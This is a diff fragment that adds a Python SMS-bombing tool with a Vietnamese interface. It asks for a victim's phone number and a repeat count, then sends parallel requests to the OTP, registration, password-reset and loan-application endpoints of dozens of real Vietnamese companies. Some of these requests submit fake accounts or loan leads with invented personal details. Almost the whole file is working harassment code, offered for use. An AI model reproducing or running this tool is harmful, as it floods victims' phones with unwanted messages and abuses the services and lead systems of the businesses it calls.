+        requests.post('https://api.popeyes.vn/api/v1/register', headers=headers, json={'phone': sdt, 'firstName': 'Nguyễn', 'lastName': 'Ngọc', 'email': 'test@hotmail.com', 'password': 'et_SECUREID()'}, timeout=5)
+    except: pass
+
+def send_otp_via_hoangphuc(sdt):
+    try:
+        headers = {'accept': 'application/json', 'content-type': 'application/x-www-form-urlencoded', 'origin': 'https://hoang-phuc.com', 'referer': 'https://hoang-phuc.com/customer/account/create/'}
+        requests.post('https://hoang-phuc.com/advancedlogin/otp/sendotp/', headers=headers, data={'action_type': '1', 'tel': sdt}, timeout=5)
+    except: pass
+
+def send_otp_via_fmcomvn(sdt):
+    try:
+        headers = {'accept': 'application/json', 'content-type': 'application/json', 'origin': 'https://fm.com.vn', 'referer': 'https://fm.com.vn/'}
+        requests.post('https://api.fmplus.com.vn/api/1.0/auth/verify/send-otp-v2', headers=headers, json={'Phone': sdt, 'LatOfMap': '106', 'LongOfMap': '108', 'Browser': ''}, timeout=5)
+    except: pass
+
+def send_otp_via_Reebokvn(sdt):
+    try:
+        headers = {'accept': 'application/json', 'content-type': 'application/json', 'origin': 'https://reebok.com.vn', 'referer': 'https://reebok.com.vn/'}
+        requests.post('https://reebok-api.hsv-tech.io/client/phone-verification/request-verification', headers=headers, json={'phoneNumber': sdt}, timeout=5)
+    except: pass
+
+def send_otp_via_thefaceshop(sdt):
+    try:
+        headers = {'accept': 'application/json', 'content-type': 'application/json', 'origin': 'https://thefaceshop.com.vn', 'referer': 'https://thefaceshop.com.vn/'}
+        requests.post('https://tfs-api.hsv-tech.io/client/phone-verification/request-verification', headers=headers, json={'phoneNumber': sdt}, timeout=5)
+    except: pass
+
+def send_otp_via_BEAUTYBOX(sdt):
+    try:
+        headers = {'accept': 'application/json', 'content-type': 'application/json', 'origin': 'https://beautybox.com.vn', 'referer': 'https://beautybox.com.vn/'}
+        requests.post('https://beautybox-api.hsv-tech.io/client/phone-verification/request-verification', headers=headers, json={'phoneNumber': sdt}, timeout=5)
+    except: pass
+
+def send_otp_via_futabus(sdt):
+    try:
+        headers = {'accept': 'application/json', 'content-type': 'application/json', 'origin': 'https://futabus.vn', 'referer': 'https://futabus.vn/'}
+        requests.post('https://api.vato.vn/api/authenticate/request_code', headers=headers, json={'phoneNumber': sdt, 'deviceId': 'd46a74f1-09b9-4db6-b022-aaa9d87e11ed', 'use_for': 'LOGIN'}, timeout=5)
+    except: pass
+
+def send_otp_via_TOKYOLIFE(sdt):
+    try:
+        headers = {'accept': 'application/json', 'content-type': 'application/json', 'origin': 'https://tokyolife.vn', 'referer': 'https://tokyolife.vn/'}
+        requests.post('https://api-prod.tokyolife.vn/khachhang-api/api/v1/auth/register', headers=headers, json={'phone_number': sdt, 'name': 'Nguyễn Quang Ngọc', 'password': 'pUL3.GFSd4MWYXp', 'email': 'reggg10tb@gmail.com', 'birthday': '2002-03-12', 'gender': 'male'}, timeout=5)
+    except: pass
+
+def send_otp_via_Cathaylife(sdt):
+    try:
+        headers = {'Accept': 'application/json', 'Content-Type': 'application/x-www-form-urlencoded', 'Origin': 'https://www.cathaylife.com.vn', 'Referer': 'https://www.cathaylife.com.vn/'}
+        data = {'memberMap': f'{{"userName":"heovi823n@gmail.com","password":"ayayayayay11","birthday":"16/08/1996","phone":"{sdt}","email":"heovinh08@gmail.com","LINK_FROM":"signUp2","memberID":"","CUSTOMER_NAME":"Nguyễn Quang Ngọc"}}', 'OTP_TYPE': 'P', 'LANGS': 'vi_VN'}
+        requests.post('https://www.cathaylife.com.vn/CPWeb/servlet/HttpDispatcher/CPZ1_0110/reSendOTP', headers=headers, data=data, timeout=5)
+    except: pass
+
+def send_otp_via_vinamilk(sdt):
+    try:
+        headers = {'accept': '*/*', 'content-type': 'text/plain;charset=UTF-8', 'origin': 'https://new.vinamilk.com.vn', 'referer': 'https://new.vinamilk.com.vn/'}
+        requests.post('https://new.vinamilk.com.vn/api/account/getotp', headers=headers, data=f'{{"type":"register","phone":"{sdt}"}}', timeout=5)
+    except: pass
+
+def send_otp_via_batdongsan(sdt):
+    try:
+        headers = {'accept': 'application/json', 'referer': 'https://batdongsan.com.vn/'}
+        requests.get('https://batdongsan.com.vn/user-management-service/api/v1/Otp/SendToRegister', params={'phoneNumber': sdt}, headers=headers, timeout=5)
+    except: pass
+
+def send_otp_via_GUMAC(sdt):
+    try:
+        headers = {'Accept': 'application/json', 'Content-Type': 'application/json', 'Origin': 'https://gumac.vn', 'Referer': 'https://gumac.vn/'}
+        requests.post('https://cms.gumac.vn/api/v1/customers/verify-phone-number', headers=headers, json={'phone': sdt}, timeout=5)
+    except: pass
+
+def send_otp_via_mutosi(sdt):
+    try:
+        headers = {'Accept': 'application/json', 'Content-Type': 'application/json', 'Origin': 'https://mutosi.com', 'Referer': 'https://mutosi.com/'}
+        requests.post('https://api-omni.mutosi.com/client/auth/register', headers=headers, json={'name': 'hà khải', 'phone': sdt, 'password': 'Vjyy1234@', 'confirm_password': 'Vjyy1234@', 'email': 'dđ@gmail.com', 'birthday': '2006-02-13', 'accept_the_terms': 1, 'receive_promotion': 1}, timeout=5)
+    except: pass
+
+def send_otp_via_vietair(sdt):
+    try:
+        headers = {'accept': 'application/json', 'content-type': 'application/x-www-form-urlencoded', 'origin': 'https://vietair.com.vn', 'referer': f'https://vietair.com.vn/khach-hang-than-quen/xac-nhan-otp-dang-ky?sq_id=30149&mobile={sdt}'}
+        data = {'op': 'PACKAGE_HTTP_POST', 'path_ajax_post': '/service03/sms/get', 'package_name': 'PK_FD_SMS_OTP', 'object_name': 'INS', 'P_MOBILE': sdt, 'P_TYPE_ACTIVE_CODE': 'DANG_KY_NHAN_OTP'}
+        requests.post('https://vietair.com.vn/Handler/CoreHandler.ashx', headers=headers, data=data, timeout=5)
+    except: pass
+
+def send_otp_via_hopiness(sdt):
+    try:
+        headers = {'Accept': '*/*', 'Content-Type': 'application/x-www-form-urlencoded', 'Origin': 'https://shopiness.vn', 'Referer': 'https://shopiness.vn/'}
+        requests.post('https://shopiness.vn/ajax/user', headers=headers, data={'action': 'verify-registration-info', 'phoneNumber': sdt, 'refCode': ''}, timeout=5)
+    except: pass
+
+def send_otp_via_Bibabo(sdt):
+    try:
+        headers = {'User-Agent': "bibabo/522", 'Accept': "application/json"}
+        requests.get("https://one.bibabo.vn/api/v1/login/otp/createOtp", params={'phone': sdt, 'reCaptchaToken': "undefined", 'appId': "7", 'version': "2"}, headers=headers, timeout=5)
+    except: pass
+
+def send_otp_via_MOCA(sdt):
+    try:
+        headers = {'User-Agent': "Pass/2.10.156", 'platform': "P_IOS-2.10.156"}
+        requests.get("https://moca.vn/moca/v2/users/role", params={'phoneNumber': sdt}, headers=headers, timeout=5)
+    except: pass
+
+def send_otp_via_vayvnd(sdt):
+    try:
+        headers = {'accept': 'application/json', 'content-type': 'application/json', 'origin': 'https://vayvnd.vn', 'referer': 'https://vayvnd.vn/'}
+        requests.post('https://api.vayvnd.vn/v2/users', headers=headers, json={'phone': sdt, 'utm': [{'utm_source': 'leadbit', 'utm_medium': 'cpa'}], 'cpaId': 2, 'cpaLeadData': {'click_id': '66A8D2827EED7B49190B756A', 'utm_campaign': '44559'}, 'sourceSite': 3, 'regScreenResolution': {'width': 1920, 'height': 1080}, 'trackingId': 'Kqoeash6OaH5e7nZHEBdTjrpAM4IiV4V9F8DldL6sByr7wKEIyAkjNoJ2d5sJ6i2'}, timeout=5)
+        requests.post('https://api.vayvnd.vn/v2/users/password-reset', headers=headers, json={'login': sdt, 'trackingId': 'Kqoeash6OaH5e7nZHEBdTjrpAM4IiV4V9F8DldL6sByr7wKEIyAkjNoJ2d5sJ6i2'}, timeout=5)
+    except: pass
+
+def send_otp_via_tima(sdt):
+    try:
+        headers = {'accept': 'text/html', 'content-type': 'application/x-www-form-urlencoded', 'origin': 'https://tima.vn', 'referer': 'https://tima.vn/vay-tien-online/'}
+        data = {'application_full_name': generate_random_name(), 'application_mobile_phone': sdt, 'CityId': '1', 'DistrictId': '16', 'rules': 'true', 'TypeTime': '1', 'application_amount': '0', 'application_term': '0', 'IsApply': '1', 'ProvinceName': 'Thành phố Hà Nội', 'DistrictName': 'Huyện Sóc Sơn', 'product_id': '2'}
+        requests.post('https://tima.vn/Borrower/RegisterLoanCreditFast', headers=headers, data=data, timeout=5)
+    except: pass
+
+def send_otp_via_paynet(sdt):
+    try:
+        headers = {'Accept': 'application/json', 'Content-Type': 'application/x-www-form-urlencoded', 'Origin': 'https://merchant.paynetone.vn', 'Referer': 'https://merchant.paynetone.vn/User/Create'}
+        requests.post('https://merchant.paynetone.vn/User/GetOTP', headers=headers, data={'MobileNumber': sdt, 'IsForget': 'N'}, verify=False, timeout=5)
+    except: pass
+
+def send_otp_via_shbfinance(sdt):
+    try:
+        headers = {'Accept': 'application/json', 'Content-Type': 'application/json', 'Origin': 'https://www.shbfinance.com.vn', 'Referer': 'https://www.shbfinance.com.vn/'}
+        json_data = {'customerName': generate_random_name(), 'mobileNumber': sdt, 'campaignCode': '', 'documentIds': 'Cash', 'year': 1996, 'provinceName': 'An Giang', 'districtName': 'Châu Đốc', 'document': 'Vay tiền mặt', 'lendingAmt': 40000000, 'loanAmt': 40000000, 'lendingPeriod': 12, 'dateOfBirth': '01-Jan-1996', 'partnerName': 'Website', 'utmSource': 'WEB', 'utmMedium': 'form', 'utmCampaign': 'vay-tien-mat'}
+        requests.post('https://customer-app-nred.shbfinance.com.vn/api/web/SubmitLoan', headers=headers, json=json_data, timeout=5)
+    except: pass
+
+def send_otp_via_mafccomvn(sdt):
+    try:
+        headers = {'accept': 'application/json', 'content-type': 'application/json', 'origin': 'https://mafc.com.vn', 'referer': 'https://mafc.com.vn/vay-tien-nhanh'}
+        json_data = {'usersName': 'tannguyen', 'password': 'mafc123!', 'income': 0, 'currAddress': 'Tp.Hcm', 'phoneNbr': sdt, 'nationalId': '034201009872', 'typeCreate': 'API', 'name': generate_random_name(), 'allowQualified': 'Y', 'email': 'b45b93f099', 'referralCode': '', 'age': '1992', 'vendorCode': 'INTERNAL_MKT', 'msgName': 'creatlead', 'consentNd13': 'Y'}
+        requests.post('https://mafc.com.vn/wp-content/themes/vixus/vaytiennhanhnew/api.php', headers=headers, json=json_data, timeout=5)
+    except: pass
+
+def send_otp_via_myviettel2(sdt):
+    try:
+        headers = {'Accept': 'application/json', 'Content-Type': 'application/json;charset=UTF-8', 'Origin': 'https://viettel.vn', 'Referer': 'https://viettel.vn/myviettel'}
+        requests.post('https://viettel.vn/api/get-otp-contract-mobile', headers=headers, json={'msisdn': sdt, 'type': 'register'}, timeout=5)
+    except: pass
+
+def send_otp_via_myviettel3(sdt):
+    try:
+        headers = {'Accept': 'application/json', 'Content-Type': 'application/json;charset=UTF-8', 'Origin': 'https://viettel.vn', 'Referer': 'https://viettel.vn/dang-ky'}
+        requests.post('https://viettel.vn/api/get-otp', headers=headers, json={'msisdn': sdt}, timeout=5)
+    except: pass
+
+def send_otp_via_DONGCRE(sdt):
+    try:
+        headers = {'accept': 'application/json', 'content-type': 'application/json; charset=utf-8', 'origin': 'https://vayvnd.vn', 'referer': 'https://vayvnd.vn/', 'site-id': '3'}
+        requests.post('https://api.vayvnd.vn/v2/users/password-reset', headers=headers, json={'login': sdt, 'trackingId': 'Kqoeash6OaH5e7nZHEBdTjrpAM4IiV4V9F8DldL6sByr7wKEIyAkjNoJ2d5sJ6i2'}, timeout=5)
+    except: pass
+
+def send_otp_via_lottemart(sdt):
+    try:
+        headers = {'accept': 'application/json', 'content-type': 'application/json', 'origin': 'https://www.lottemart.vn', 'referer': 'https://www.lottemart.vn/signup'}
+        requests.post('https://www.lottemart.vn/v1/p/mart/bos/vi_bdg/V1/mart-sms/sendotp', headers=headers, json={'username': sdt, 'case': 'register'}, timeout=5)
+    except: pass
+
+def send_otp_via_fptmk(sdt):
+    try:
+        headers = {'accept': '*/*', 'referer': 'https://fptplay.vn/'}
+        requests.post('https://api.fptplay.net/api/v7.1_w/user/otp/reset_password_otp?st=0X65mEX0NBfn2pAmdMIC1g&e=1722365955&device=Microsoft%20Edge(version%253A127.0.0.0)&drm=1', headers=headers, json={'phone': sdt, 'country_code': 'VN', 'client_id': 'vKyPNd1iWHodQVknxcvZoWz74295wnk8'}, timeout=5)
+    except: pass
+
+def send_otp_via_xanhsmzalo(sdt):
+    try:
+        if sdt.startswith('09') or sdt.startswith('03'): sdt = '+84' + sdt[1:]
+        headers = {'User-Agent': "UserApp/3.15.0", 'Content-Type': "application/json"}
+        requests.post("https://api.gsm-api.net/auth/v1/public/otp/send", params={'aud': "user_app", 'platform': "ios"}, data=json.dumps({"is_forgot_password": False, "phone": sdt, "provider": "ZNS_ZALO"}), headers=headers, timeout=5)
+    except: pass
+
+def send_otp_via_winmart(sdt):
+    pass
+
+def send_otp_via_vietloan2(sdt):
+    pass
+
+def send_otp_via_mutosi1(sdt):
+    pass
+
+def send_otp_via_modcha35(sdt):
+    pass
+
+def send_otp_via_TINIWORLD(sdt):
+    pass
+
+
+def safe_send(func, phone):
+    try:
+        func(phone)
+        return True
+    except Exception:
+        return False
+
+def main():
+    print_header()
+    
+    phone = Prompt.ask("[bold magenta]Nhập số điện thoại (VD: 0912345678)[/]")
+    if not phone.isdigit() or len(phone) < 9:
+        console.print("[red]Số điện thoại không hợp lệ![/]")
+        return
+        
+    repeat_count = int(Prompt.ask("[bold magenta]Nhập số vòng lặp spam[/]", default="1"))
+
+    otp_functions = [
+        send_otp_via_sapo, send_otp_via_viettel, send_otp_via_medicare, send_otp_via_tv360,
+        send_otp_via_dienmayxanh, send_otp_via_kingfoodmart, send_otp_via_mocha, send_otp_via_fptdk,
+        send_otp_via_fptmk, send_otp_via_VIEON, send_otp_via_ghn, send_otp_via_lottemart,
+        send_otp_via_DONGCRE, send_otp_via_shopee, send_otp_via_TGDD, send_otp_via_fptshop,
+        send_otp_via_WinMart, send_otp_via_vietloan, send_otp_via_lozi, send_otp_via_F88,
+        send_otp_via_spacet, send_otp_via_vinpearl, send_otp_via_traveloka, send_otp_via_dongplus,
+        send_otp_via_longchau, send_otp_via_galaxyplay, send_otp_via_emartmall,
+        send_otp_via_ahamove, send_otp_via_ViettelMoney, send_otp_via_xanhsmsms, send_otp_via_xanhsmzalo,
+        send_otp_via_popeyes, send_otp_via_ACHECKIN, send_otp_via_APPOTA, send_otp_via_Watsons,
+        send_otp_via_hoangphuc, send_otp_via_fmcomvn, send_otp_via_Reebokvn, send_otp_via_thefaceshop,
+        send_otp_via_BEAUTYBOX, send_otp_via_winmart, send_otp_via_futabus,
+        send_otp_via_ViettelPost, send_otp_via_myviettel2, send_otp_via_myviettel3, send_otp_via_TOKYOLIFE,
+        send_otp_via_30shine, send_otp_via_Cathaylife, send_otp_via_vinamilk,
+        send_otp_via_vietloan2, send_otp_via_batdongsan, send_otp_via_GUMAC, send_otp_via_mutosi,
+        send_otp_via_mutosi1, send_otp_via_vietair, send_otp_via_FAHASA, send_otp_via_hopiness,
+        send_otp_via_modcha35, send_otp_via_Bibabo, send_otp_via_MOCA, send_otp_via_pantio,
+        send_otp_via_Routine, send_otp_via_vayvnd, send_otp_via_tima, send_otp_via_moneygo,
+        send_otp_via_takomo, send_otp_via_paynet, send_otp_via_pico, send_otp_via_PNJ, send_otp_via_TINIWORLD,
+        send_otp_via_BACHHOAXANH, send_otp_via_mafccomvn, send_otp_via_phuclong, send_otp_via_shbfinance
+    ]
+
+    total_tasks = len(otp_functions) * repeat_count
+
+    console.print(f"\n[cyan][*] Bắt đầu spam {total_tasks} requests tới {phone}...[/]\n")
+
+    with Progress(
+        SpinnerColumn(),
+        TextColumn("[progress.description]{task.description}"),
+        BarColumn(complete_style="#00FFFF", finished_style="#00FF00"),
+        TextColumn("[progress.percentage]{task.percentage:>3.0f}%"),
+        TimeElapsedColumn(),
+        console=console
+    ) as progress:
+        task = progress.add_task("[bold #FF69B4]Đang bắn SMS...", total=total_tasks)
+
+        for i in range(repeat_count):
+            # Dùng ThreadPoolExecutor để bắn song song (giới hạn 10 luồng để không bị block IP)
+            with ThreadPoolExecutor(max_workers=10) as executor:
+                futures = [executor.submit(safe_send, func, phone) for func in otp_functions]
+                
+                # Cập nhật progress bar mỗi khi 1 request hoàn thành
+                for future in as_completed(futures):
+                    progress.update(task, advance=1)
+
+    console.print(f"\n[bold green]✔ Đã hoàn tất spam SMS vào {phone}![/]")
+    input("\nNhấn Enter để thoát...")
+
+if __name__ == "__main__":
+    try:
+        main()
+    except KeyboardInterrupt:
+        console.print("\n[bold red]Đã dừng tool![/]")
